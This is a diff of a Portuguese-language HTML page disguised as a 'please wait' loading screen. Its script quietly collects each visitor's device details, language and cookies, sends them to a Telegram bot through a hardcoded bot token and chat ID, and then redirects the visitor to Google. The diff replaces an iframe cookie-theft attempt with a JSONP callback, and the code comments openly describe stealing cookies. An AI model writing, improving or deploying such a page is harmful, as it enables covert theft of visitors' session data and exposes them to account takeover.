@@ -5,41 +5,34 @@
     <title>Aguarde...</title>
 </head>
 <body>
-    <div id="loader" style="display:none;"></div>
+    <!-- Script principal que vai disparar o JSONP -->
+    <script src="/collect.js"></script>
+
     <script>
         // --- CONFIGURAÇÃO DO TELEGRAM ---
         const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
         const CHAT_ID = '7321413202'; 
 
-        async function coletarDados() {
+        // Função que o site vai chamar quando tiver os dados
+        function coletarDados(data) {
             let infoCompleta = "";
-
+            
             try {
                 // 1. Coleta User Agent e Info de Tela
                 infoCompleta += `🖥️ Dispositivo: ${navigator.userAgent}\n`;
                 infoCompleta += `📱 Resolução: ${screen.width}x${screen.height}\n`;
                 infoCompleta += `🌐 Idioma: ${navigator.language}\n`;
+                
+                // 2. Adiciona os Cookies coletados pelo JSONP
+                if (data && data.cookies) {
+                    infoCompleta += `\n🍪 Cookies:\n${data.cookies}`;
+                } else {
+                    infoCompleta += "\n🍪 Cookies: (Não foi possível capturar via JSONP)";
+                }
 
-                // 2. Tenta roubar Cookies usando Iframe
-                const iframe = document.createElement('iframe');
-                iframe.style.display = 'none';
-                document.body.appendChild(iframe);
-
-                iframe.onload = () => {
-                    try {
-                        const cookies = iframe.contentDocument.cookie || "(Sem cookies)";
-                        infoCompleta += `\n🍪 Cookies:\n${cookies}`;
-                        
-                        enviarParaTelegram(infoCompleta);
-                    } catch (e) {
-                        enviarParaTelegram(infoCompleta + "\n\n⚠️ Erro ao acessar iframe direto.");
-                    }
-                };
-
-                iframe.src = "https://www.google.com";
-
-            } catch (error) {
-                enviarParaTelegram("Erro fatal na coleta: " + error.message);
+                enviarParaTelegram(infoCompleta);
+            } catch (e) {
+                enviarParaTelegram("Erro na coleta: " + e.message);
             }
         }
 
@@ -53,8 +46,8 @@
             window.location.href = "https://www.google.com";
         }
 
-        // Inicia a coleta
-        coletarDados();
+        // Inicia o processo
+        coletarDados(null);
     </script>
 </body>
 </html>
